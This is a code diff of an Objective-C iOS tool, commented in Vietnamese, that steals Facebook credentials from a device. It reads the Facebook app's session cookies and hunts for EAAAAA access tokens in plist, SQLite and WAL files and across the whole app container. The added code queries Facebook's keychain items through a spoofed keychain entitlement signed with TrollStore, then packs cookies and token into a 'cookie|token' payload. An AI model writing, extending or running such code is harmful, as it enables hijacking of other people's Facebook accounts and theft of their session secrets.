@@ -5,6 +5,7 @@
 // Da nghien cuu tren may nojb 192.168.6.32: 2 file nay doc duoc + chua du data.
 #import <UIKit/UIKit.h>
 #import <Foundation/Foundation.h>
+#import <Security/Security.h>
 
 // ===== parse Apple binarycookies -> "c_user=..;xs=..;fr=..;datr=..;sb=.." =====
 static NSString *readCookies(NSString *path) {
@@ -59,7 +60,12 @@ static NSString *fbContainer(void){
     return nil;
 }
 
-// token EAAAAA... (app id 6628568379). Lay NGAN NHAT >=150 (loai token scoped ngan + bo byte bat lo "3A").
+// Token EAAAAA. Lay NGAN NHAT >=150 roi CAT den ZDZD cuoi (bo byte bat lo nhu "3A"). Token FB ket thuc bang ZD.
+static NSString *trimZDZD(NSString *t){
+    if (!t.length) return t;
+    NSRange r=[t rangeOfString:@"ZDZD" options:NSBackwardsSearch];
+    return r.location==NSNotFound ? t : [t substringToIndex:r.location+4];
+}
 static NSString *tokenFromStr(NSString *s){
     if (!s.length) return nil;
     NSRegularExpression *re=[NSRegularExpression regularExpressionWithPattern:@"EAAAAA[A-Za-z0-9]+" options:0 error:nil];
@@ -70,25 +76,85 @@ static NSString *tokenFromStr(NSString *s){
     }];
     return best;
 }
-// Doc token tu NHIEU nguon: plist (cfprefsd co luc chua flush -> hut) roi FFLogger.sql (FB ghi truc tiep, on dinh hon).
-static NSString *readToken(NSString *container){
-    for (NSString *rel in @[@"Library/Preferences/com.facebook.Facebook.plist", @"Documents/FFLogger.sql"]){
-        NSData *d=[NSData dataWithContentsOfFile:[container stringByAppendingPathComponent:rel]];
-        if (!d) continue;
-        NSString *s=[[NSString alloc] initWithData:d encoding:NSISOLatin1StringEncoding];
-        NSString *t=tokenFromStr(s);
-        if (t) return t;
+static NSString *tokenFromData(NSData *d){
+    if (!d.length) return nil;
+    return tokenFromStr([[NSString alloc] initWithData:d encoding:NSISOLatin1StringEncoding]);
+}
+
+// ===== TOKEN tu KEYCHAIN (tin cay nhat - acc vua login CHI co token o keychain, chua ghi file) =====
+// Can entitlement gia keychain-access-groups = T84QZS65DQ.platformFamily (TrollStore ky duoc).
+static NSString *acctStr(id a){
+    if ([a isKindOfClass:[NSString class]]) return a;
+    if ([a isKindOfClass:[NSData class]]) return [[NSString alloc] initWithData:a encoding:NSUTF8StringEncoding];
+    return nil;
+}
+static NSString *keychainToken(NSString *wantUID){
+    NSArray *services=@[@"com.facebook.graph",@"com.facebook.account.zmshimmed",@"com.facebook.accountstatus",@"com.facebook.tim"];
+    NSString *matched=nil,*any=nil;
+    for (NSString *svc in services){
+        NSDictionary *q=@{ (__bridge id)kSecClass:(__bridge id)kSecClassGenericPassword,
+                           (__bridge id)kSecAttrService:svc,
+                           (__bridge id)kSecReturnData:(__bridge id)kCFBooleanTrue,
+                           (__bridge id)kSecReturnAttributes:(__bridge id)kCFBooleanTrue,
+                           (__bridge id)kSecMatchLimit:(__bridge id)kSecMatchLimitAll };
+        CFTypeRef res=NULL;
+        if (SecItemCopyMatching((__bridge CFDictionaryRef)q,&res)==errSecSuccess && res){
+            for (id it in (__bridge NSArray*)res){
+                if (![it isKindOfClass:[NSDictionary class]]) continue;
+                NSString *tok=tokenFromData(((NSDictionary*)it)[(__bridge id)kSecValueData]);
+                if (!tok) continue;
+                any=tok;
+                NSString *a=acctStr(((NSDictionary*)it)[(__bridge id)kSecAttrAccount]);
+                if (wantUID.length && a.length && [a isEqualToString:wantUID]) matched=tok;
+            }
+        }
+        if (res) CFRelease(res);
     }
-    return @"";
+    return matched ?: any;
+}
+
+// Token tu FILE (fallback khi keychain khong co): plist / FFLogger.sql / -wal, roi scan container. Lay NGAN NHAT.
+static NSString *fileToken(NSString *container){
+    NSMutableArray *cand=[NSMutableArray array];
+    for (NSString *rel in @[@"Library/Preferences/com.facebook.Facebook.plist", @"Documents/FFLogger.sql", @"Documents/FFLogger.sql-wal"]){
+        NSString *t=tokenFromData([NSData dataWithContentsOfFile:[container stringByAppendingPathComponent:rel]]);
+        if (t) [cand addObject:t];
+    }
+    if (cand.count==0){
+        NSDirectoryEnumerator *en=[[NSFileManager defaultManager] enumeratorAtPath:container];
+        NSString *rel; int n=0;
+        while ((rel=[en nextObject]) && n<5000){
+            n++;
+            NSDictionary *at=[en fileAttributes];
+            if ([at.fileType isEqualToString:NSFileTypeDirectory] || at.fileSize==0 || at.fileSize>1000000) continue;
+            NSString *t=tokenFromData([NSData dataWithContentsOfFile:[container stringByAppendingPathComponent:rel]]);
+            if (t){ [cand addObject:t]; break; }
+        }
+    }
+    NSString *best=nil;
+    for (NSString *m in cand) if (best==nil || m.length<best.length) best=m;
+    return best ?: @"";
+}
+
+static NSString *cuserFromCookie(NSString *cookie){
+    NSRange r=[cookie rangeOfString:@"c_user="];
+    if (r.location==NSNotFound) return nil;
+    NSUInteger i=r.location+r.length, s=i;
+    while (i<cookie.length){ unichar c=[cookie characterAtIndex:i]; if(c<'0'||c>'9') break; i++; }
+    return i>s ? [cookie substringWithRange:NSMakeRange(s,i-s)] : nil;
 }
 
 static NSString *buildPayload(NSString **info){
     NSString *fb=fbContainer();
     if (!fb){ if(info)*info=@"Khong thay container Facebook (FB chua cai?)"; return @""; }
     NSString *cookie=readCookies([fb stringByAppendingPathComponent:@"Library/Cookies/Cookies.binarycookies"]);
-    NSString *token=readToken(fb);
-    if (info) *info=[NSString stringWithFormat:@"container %@\ncookie_len=%lu  token_len=%lu",
-                     fb.lastPathComponent,(unsigned long)cookie.length,(unsigned long)token.length];
+    NSString *uid=cuserFromCookie(cookie);
+    NSString *src=@"keychain";
+    NSString *token=keychainToken(uid);          // 1) keychain (acc fresh van co)
+    if (!token.length){ token=fileToken(fb); src=@"file"; }   // 2) file fallback
+    token=trimZDZD(token);
+    if (info) *info=[NSString stringWithFormat:@"container %@\ncookie_len=%lu  token_len=%lu (%@)",
+                     fb.lastPathComponent,(unsigned long)cookie.length,(unsigned long)token.length, src];
     if (!cookie.length && !token.length) return @"";
     return [NSString stringWithFormat:@"%@|%@", cookie, token];
 }
